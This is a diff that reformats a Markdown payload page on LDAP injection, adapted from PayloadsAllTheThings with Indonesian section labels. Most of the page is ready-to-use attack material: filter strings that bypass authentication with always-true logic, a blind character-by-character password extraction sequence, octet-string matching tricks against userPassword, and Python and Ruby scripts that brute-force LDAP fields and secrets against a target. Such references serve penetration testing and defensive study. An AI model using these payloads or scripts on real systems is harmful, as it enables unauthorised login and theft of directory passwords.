@@ -1,63 +1,59 @@
 # LDAP Injection
 
-Source page: https://hexbrainai.com/payloads/LDAP%20Injection
+---
 
-## Overview
+> Kategori: **Injection & Parsing** · Total Bab: **8** · Sumber: https://hexbrainai.com/payloads/LDAP%20Injection
+
+---
+
+## 1. Overview
 
 > LDAP Injection is an attack used to exploit web based applications that construct LDAP statements based on user input. When an application fails to properly sanitize user input, it's possible to modify LDAP statements using a local proxy.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#ldap-injection
 
-## Methodology
+---
+
+## 2. Methodology
 
 LDAP Injection is a vulnerability that occurs when user-supplied input is used to construct LDAP queries without proper sanitization or escaping
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#methodology
 
-## Methodology > Authentication Bypass
+---
+
+## 3. Methodology > Authentication Bypass
 
 Attempt to manipulate the filter logic by injecting always-true conditions.
 
-Example 1
-: This LDAP query exploits logical operators in the query structure to potentially bypass authentication
+**Example 1**: This LDAP query exploits logical operators in the query structure to potentially bypass authentication
 
-sql
-3 lines
-Copy
-
-```
+```sql
 user  = *)(uid=*))(|(uid=*
 pass  = password
 query = (&(uid=*)(uid=*))(|(uid=*)(userPassword={MD5}X03MO1qnZdYdgyfeuILPmQ==))
 ```
 
-Example 2
-: This LDAP query exploits logical operators in the query structure to potentially bypass authentication
+**Example 2**: This LDAP query exploits logical operators in the query structure to potentially bypass authentication
 
-sql
-3 lines
-Copy
-
-```
+```sql
 user  = admin)(!(&(1=0
 pass  = q))
 query = (&(uid=admin)(!(&(1=0)(userPassword=q))))
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#authentication-bypass
 
-## Methodology > Blind Exploitation
+---
+
+## 4. Methodology > Blind Exploitation
 
 This scenario demonstrates LDAP blind exploitation using a technique similar to binary search or character-based brute-forcing to discover sensitive information like passwords. It relies on the fact that LDAP filters respond differently to queries based on whether the conditions match or not, without directly revealing the actual password.
 
-sql
-15 lines
-Copy
-
-```
+```sql
 (&(sn=administrator)(password=*))    : OK
 (&(sn=administrator)(password=A*))   : KO
 (&(sn=administrator)(password=B*))   : KO
@@ -75,26 +71,22 @@ Copy
 (&(sn=administrator)(password=MYKE)) : OK
 ```
 
-LDAP Filter Breakdown
-:
+**LDAP Filter Breakdown**:
 
-- & : Logical AND operator, meaning all conditions inside must be true.
-- (sn=administrator) : Matches entries where the sn (surname) attribute is administrator.
-- (password=X*) : Matches entries where the password starts with X (case-sensitive). The asterisk (*) is a wildcard, representing any remaining characters.
+- `&`: Logical AND operator, meaning all conditions inside must be true.
+- `(sn=administrator)`: Matches entries where the sn (surname) attribute is administrator.
+- `(password=X*)`: Matches entries where the password starts with X (case-sensitive). The asterisk (*) is a wildcard, representing any remaining characters.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#blind-exploitation
 
-## Defaults Attributes
+---
 
-Can be used in an injection like
-*)(ATTRIBUTE_HERE=*
+## 5. Defaults Attributes
 
-shell
-9 lines
-Copy
+Can be used in an injection like `*)(ATTRIBUTE_HERE=*`
 
-```
+```shell
 userPassword
 surname
 name
@@ -106,39 +98,31 @@ givenName
 commonName
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#defaults-attributes
 
-## Exploiting userPassword Attribute
+---
 
-userPassword
-attribute is not a string like the
-cn
-attribute for example but it’s an OCTET STRING
-In LDAP, every object, type, operator etc. is referenced by an OID : octetStringOrderingMatch (OID 2.5.13.18).
+## 6. Exploiting userPassword Attribute
+
+`userPassword` attribute is not a string like the `cn` attribute for example but it’s an OCTET STRING In LDAP, every object, type, operator etc. is referenced by an OID : octetStringOrderingMatch (OID 2.5.13.18).
 
 > octetStringOrderingMatch (OID 2.5.13.18): An ordering matching rule that will perform a bit-by-bit comparison (in big endian ordering) of two octet string values until a difference is found. The first case in which a zero bit is found in one value but a one bit is found in another will cause the value with the zero bit to be considered less than the value with the one bit.
 
-shell
-3 lines
-Copy
-
-```
+```shell
 userPassword:2.5.13.18:=\xx (\xx is a byte)
 userPassword:2.5.13.18:=\xx\xx
 userPassword:2.5.13.18:=\xx\xx\xx
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#exploiting-userpassword-attribute
 
-## Scripts > Discover Valid LDAP Fields
+---
 
-python
-16 lines
-Copy
+## 7. Scripts > Discover Valid LDAP Fields
 
-```
+```python
 #!/usr/bin/python3
 import requests
 import string
@@ -157,16 +141,14 @@ for i in world:
 print(fields)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#discover-valid-ldap-fields
 
-## Scripts > Special Blind LDAP Injection
+---
 
-python
-13 lines
-Copy
+## 8. Scripts > Special Blind LDAP Injection
 
-```
+```python
 #!/usr/bin/python3
 import requests, string
 alphabet = string.ascii_letters + string.digits + "_@{}-/()!\"$%=^[]:;"
@@ -182,14 +164,9 @@ for i in range(50):
             break
 ```
 
-Exploitation script by
-@noraj
+Exploitation script by [@noraj](https://github.com/noraj)
 
-ruby
-16 lines
-Copy
-
-```
+```ruby
 #!/usr/bin/env ruby
 require 'net/http'
 alphabet = [*'a'..'z', *'A'..'Z', *'0'..'9'] + '_@{}-/()!"$%=^[]:;'.split('')
@@ -208,6 +185,6 @@ flag = ''
 end
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/noraj
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LDAP%20Injection/README.md#special-blind-ldap-injection
